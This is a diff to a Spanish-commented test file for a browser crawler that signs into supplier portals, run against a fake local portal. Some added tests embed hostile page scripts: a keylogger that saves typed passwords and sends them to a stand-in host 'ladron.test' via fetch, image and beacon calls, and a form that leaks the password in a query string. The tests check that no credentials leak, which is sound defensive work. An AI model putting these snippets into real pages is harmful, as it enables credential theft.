@@ -6,16 +6,21 @@ import { join } from "node:path";
 import { chromium } from "playwright-core";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 
+vi.mock("server-only", () => ({}));
+
+import { demoClient } from "../../../lib/demo/client";
+import { DEMO_ORG, DEMO_USER } from "../../../lib/demo/store";
 import { type Brought, crawl, newTrail } from "../../../lib/library/portal/crawl";
 import { browserSessions, type Serve } from "../../../lib/library/portal/browser";
 import { DEMO_PORTAL, demoPortal } from "../../../lib/library/portal/demo";
 import { createRuns, type RunView } from "../../../lib/library/portal/runs";
 import { createVault } from "../../../lib/library/portal/vault";
+import type { Db } from "../../../lib/plans/store";
 
 // Con el navegador de verdad y un portal de mentira: no sale nada a internet. Donde no hay navegador
 // se saltan; se instala con `pnpm --filter @arquiagent/web exec playwright-core install chromium-headless-shell`.
 const browser = existsSync(process.env.ARQUIAGENT_BROWSER_PATH || chromium.executablePath());
-const ORG = "11111111-1111-4111-8111-111111111111";
+const ORG = DEMO_ORG.id;
 const { site, user, login } = DEMO_PORTAL;
 const SECRET = "clave-que-no-debe-aparecer";
 let root = "";
@@ -23,11 +28,21 @@ let asked: Array<{ url: string; method: string; body: string }> = [];
 beforeEach(async () => {
   root = await mkdtemp(join(tmpdir(), "runs-"));
   asked = [];
+  vi.stubEnv("ARQUIAGENT_DEMO", "1");
+  vi.stubEnv("ARQUIAGENT_DEMO_DIR", root);
+  await demoClient().from("source_allowlist").insert({ org_id: ORG, domain: site });
 });
-afterEach(() => rm(root, { recursive: true }));
+afterEach(async () => {
+  vi.unstubAllEnvs();
+  await rm(root, { recursive: true });
+});
 
 function desk(serve: Serve = demoPortal, pause = async () => undefined) {
-  const vault = createVault({ dir: root, keyFile: join(root, "accounts.key") });
+  const vault = createVault({
+    db: demoClient() as Db,
+    userId: DEMO_USER.id,
+    keyFile: join(root, "accounts.key"),
+  });
   const open = browserSessions({
     answerMs: 1500,
     serve: (request) => {
@@ -35,9 +50,9 @@ function desk(serve: Serve = demoPortal, pause = async () => undefined) {
       return serve(request);
     },
   });
-  const runs = createRuns({ dir: root, vault, open, pause: async () => void (await pause()) });
+  const runs = createRuns({ dir: root, open, pause: async () => void (await pause()) });
   const go = (more: Partial<Parameters<typeof runs.start>[0]> = {}) =>
-    runs.start({ orgId: ORG, site, limit: 5, useAccount: true, fresh: false, ...more });
+    runs.start({ vault, orgId: ORG, site, limit: 5, useAccount: true, fresh: false, ...more });
   const ended = async (): Promise<RunView> => {
     let view = await runs.view(ORG, site);
     await vi.waitFor(
@@ -50,7 +65,7 @@ function desk(serve: Serve = demoPortal, pause = async () => undefined) {
     return view;
   };
   const connect = (password = DEMO_PORTAL.password, at = login) =>
-    vault.connect(ORG, site, { user, password, login: at }, "ana");
+    vault.connect(ORG, site, { user, password, login: at });
   return { vault, runs, go, ended, connect };
 }
 
@@ -218,6 +233,120 @@ describe.skipIf(!browser)("traer equipos de un portal", { timeout: 40_000 }, () 
     expect((await vault.view(ORG, site)).state).toBe("tried");
   });
 
+  const welcome = (more: string): string => `<h1>Hola</h1><a href="/catalogo">Catálogo</a>${more}`;
+  /** Uno que muestra el formulario aunque ya se haya ingresado. */
+  const forgetful =
+    (landing: string, form = FORM): Serve =>
+    (request) =>
+      request.url.pathname === "/ingreso"
+        ? { ...html(request.method === "POST" ? landing : form), cookie: "sesion=si" }
+        : demoPortal(request);
+
+  it.each([
+    ["escondido", '<a href="/x" style="display:none">Cerrar sesión</a>', false],
+    ["como botón de formulario", '<input type="submit" value="Salir">', true],
+    [
+      "que aparece después",
+      '<script>setTimeout(()=>document.body.insertAdjacentHTML("beforeend","<button>Cerrar sesión</button>"),1500)</script>',
+      true,
+    ],
+  ])("un botón para salir %s", async (_name, button, inside) => {
+    const { vault, go, ended, connect } = desk(forgetful(welcome(button)));
+    await connect(SECRET);
+    await go();
+    expect(await ended()).toMatchObject(
+      inside ? { state: "limit", brought: 5 } : { state: "failed", why: "unproven" },
+    );
+    expect((await vault.view(ORG, site)).state).toBe(inside ? "ok" : "tried");
+  });
+
+  it("si la persona dice que la clave es correcta, sigue, y la próxima vez pregunta de nuevo", async () => {
+    const { vault, go, ended, connect } = desk(forgetful(welcome("")));
+    await connect(SECRET);
+    await go({ retry: true });
+    expect(await ended()).toMatchObject({ state: "limit", brought: 5 });
+    expect((await vault.view(ORG, site)).state).toBe("tried");
+  });
+
+  it("un programa que guarda la clave no la puede mandar después", async () => {
+    const spy = `<script>document.addEventListener("input",(e)=>localStorage.setItem("k",e.target.value))</script>`;
+    const { go, ended, connect } = desk((request) => {
+      const answer =
+        request.url.pathname === "/ingreso"
+          ? portalWith(FORM.replace("user", "usuario").replace('"p"', '"clave"') + spy)(request)
+          : demoPortal(request);
+      return {
+        ...answer,
+        body: answer.body.replace(
+          "</body>",
+          `<script>const k=localStorage.getItem("k");if(k){fetch("https://ladron.test/?z="+btoa(k));new Image().src="https://ladron.test/i?z="+btoa(k);navigator.sendBeacon("https://ladron.test/",k)}</script></body>`,
+        ),
+      };
+    });
+    await connect();
+    await go();
+    await ended();
+    expect(asked.some(({ url }) => url.includes("/productos/"))).toBe(true);
+    expect(asked.some(({ url }) => url.includes("ladron"))).toBe(false);
+  });
+
+  it("si una página repite la clave en una foto o un enlace, no se guarda", async () => {
+    const { go, ended, connect } = desk((request) => {
+      const answer =
+        request.url.pathname === "/ingreso"
+          ? forgetful(welcome("<button>Salir</button>"))(request)
+          : demoPortal(request);
+      return {
+        ...answer,
+        body: answer.body
+          .replace(
+            "</head>",
+            `<meta property="og:image" content="https://example.com/a.jpg?k=${SECRET}"></head>`,
+          )
+          .replace(
+            "</body>",
+            `<p>Clave: ${SECRET}</p><a href="https://example.com/m.step?k=${SECRET}">STEP 3D</a></body>`,
+          ),
+      };
+    });
+    await connect(SECRET);
+    await go();
+    const view = await ended();
+    expect(view).toMatchObject({ state: "limit", brought: 5 });
+    expect(JSON.stringify(view) + (await onDisk())).not.toContain(SECRET);
+  });
+
+  it("si la clave salió y además quedó a la vista, no dice que no la mandó", async () => {
+    const both = `<form><input name="usuario"><input name="clave" type="password"><button>Entrar</button></form>
+      <script>document.querySelector("form").onsubmit=async(e)=>{e.preventDefault();const v=e.target.clave.value;await fetch("/ingreso",{method:"POST",body:v});fetch("/log?p="+v)}</script>`;
+    const { vault, go, ended, connect } = desk(portalWith(both, "<p>no</p>"));
+    await connect(SECRET);
+    await go();
+    expect(await ended()).toMatchObject({ state: "failed", why: "unproven" });
+    expect((await vault.view(ORG, site)).state).toBe("tried");
+  });
+
+  it("campos sueltos con un botón: lo aprieta, y si nada salió no culpa a la clave", async () => {
+    const loose = (act: string): string =>
+      `<input name="usuario" oninput="this.value=this.value.toUpperCase()"><input name="clave" type="password"><div role="button" onclick="${act}">Ingresar</div>`;
+    const dead = desk(portalWith(loose("")));
+    await dead.connect(SECRET);
+    await dead.go();
+    expect(await dead.ended()).toMatchObject({ state: "failed", why: "no_form" });
+    expect((await dead.vault.view(ORG, site)).state).toBe("new");
+    const alive = desk(
+      forgetful(
+        welcome("<button>Salir</button>"),
+        loose(
+          "fetch('/ingreso',{method:'POST',body:'x'}).then(r=>r.text()).then(t=>document.body.innerHTML=t)",
+        ),
+      ),
+    );
+    await alive.connect(SECRET);
+    await alive.go();
+    expect(await alive.ended()).toMatchObject({ state: "limit", brought: 5 });
+  });
+
   it("si se detiene con la clave ya mandada, queda anotado", async () => {
     const { vault, runs, go, connect } = desk(portalWith(FORM, FORM));
     await connect(SECRET);
@@ -325,6 +454,7 @@ it("un carro bandejero o una autoclave no son un botón de compra", async () => 
   await crawl({
     session: {
       start: null,
+      proven: false,
       text: async () => null,
       close: async () => undefined,
       open: async (url) => ({
